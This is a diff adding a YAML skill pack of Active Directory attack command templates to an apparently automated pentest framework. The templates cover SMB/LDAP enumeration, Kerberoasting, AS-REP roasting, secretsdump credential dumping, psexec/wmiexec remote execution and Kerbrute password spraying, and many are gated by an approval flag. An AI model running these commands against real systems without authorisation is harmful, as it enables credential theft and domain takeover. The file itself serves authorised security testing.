@@ -1,0 +1,19 @@
+pack: ad
+description: Active Directory and SMB/LDAP/Kerberos enumeration and exploitation.
+skills:
+  - {id: ad-enum4linux, name: Enum4linux full enum, tool: cli, argv: [enum4linux, -a, "{target}"], tags: [ad, smb, enum], parser: lines, produces: enum4linux, timeout: 300}
+  - {id: ad-smb-list, name: SMB share list, tool: cli, argv: [smbclient, -L, "//{target}", -N], tags: [ad, smb], parser: lines, produces: ad_smb_shares, timeout: 60}
+  - {id: ad-rpc-users, name: RPC domain users, tool: cli, argv: [rpcclient, -U, "", -N, "{target}", -c, enumdomusers], tags: [ad, smb, users], parser: lines, produces: ad_users, timeout: 60}
+  - {id: ad-ldap-rootdse, name: LDAP rootDSE, tool: cli, argv: [ldapsearch, -x, -H, "ldap://{target}", -s, base], tags: [ad, ldap], parser: text, produces: ad_rootdse, timeout: 60}
+  - {id: ad-nmap-smb-vuln, name: SMB vulnerability scripts, tool: cli, argv: [nmap, -Pn, -p, "445", --script, "smb-vuln-*", "{target}"], tags: [ad, smb, vuln], parser: lines, produces: smb_vulns, timeout: 300}
+  - {id: ad-bloodhound, name: BloodHound collection, tool: cli, argv: [bloodhound-python, -d, "{domain}", -u, "{username}", -p, "{password}", -ns, "{dc_ip}", -c, all], tags: [ad, bloodhound], parser: lines, produces: bloodhound, timeout: 600, approval: true}
+  - {id: ad-kerberoast, name: Kerberoast SPNs, tool: cli, argv: [impacket-GetUserSPNs, "{domain}/{username}:{password}", -dc-ip, "{dc_ip}", -request], tags: [ad, kerberos, creds], parser: regex, pattern: "\\$krb5tgs\\$[^\\s]+", produces: kerberoast_hashes, timeout: 300, approval: true}
+  - {id: ad-asrep, name: AS-REP roast, tool: cli, argv: [impacket-GetNPUsers, "{domain}/", -dc-ip, "{dc_ip}", -no-pass, -usersfile, "{wordlist}"], tags: [ad, kerberos, creds], parser: regex, pattern: "\\$krb5asrep\\$[^\\s]+", produces: asrep_hashes, timeout: 300, approval: true}
+  - {id: ad-secretsdump, name: Secretsdump, tool: cli, argv: [impacket-secretsdump, "{domain}/{username}:{password}@{dc_ip}"], tags: [ad, dump, creds], parser: lines, produces: secretsdump, timeout: 600, approval: true}
+  - {id: ad-psexec, name: PsExec, tool: cli, argv: [impacket-psexec, "{domain}/{username}:{password}@{dc_ip}"], tags: [ad, exec], parser: text, produces: psexec, timeout: 120, approval: true}
+  - {id: ad-wmiexec, name: WMIExec, tool: cli, argv: [impacket-wmiexec, "{domain}/{username}:{password}@{dc_ip}"], tags: [ad, exec], parser: text, produces: wmiexec, timeout: 120, approval: true}
+  - {id: ad-certipy, name: Certipy ADCS audit, tool: cli, argv: [certipy, find, -u, "{username}@{domain}", -p, "{password}", -dc-ip, "{dc_ip}"], tags: [ad, adcs], parser: lines, produces: certipy, timeout: 300, approval: true}
+  - {id: ad-nxc-smb, name: NetExec SMB auth check, tool: cli, argv: [nxc, smb, "{target}", -u, "{username}", -p, "{password}"], tags: [ad, smb, creds], parser: lines, produces: nxc_smb, timeout: 120, approval: true}
+  - {id: ad-kerbrute-spray, name: Kerbrute password spray, tool: cli, argv: [kerbrute, passwordspray, -d, "{domain}", --dc, "{dc_ip}", "{wordlist}", "{password}"], tags: [ad, kerberos, creds], parser: lines, produces: kerb_spray, timeout: 600, approval: true}
+  - {id: ad-zerologon-check, name: ZeroLogon check, tool: cli, argv: [nmap, -Pn, -p, "445", --script, smb-vuln-zerologon, "{target}"], tags: [ad, vuln], parser: lines, produces: zerologon, timeout: 180}
+  - {id: ad-petitpotam-check, name: Coercion endpoint check, tool: cli, argv: [nmap, -Pn, -p, "445", --script, smb2-security-mode, "{target}"], tags: [ad, coercion], parser: lines, produces: smb_signing, timeout: 120}
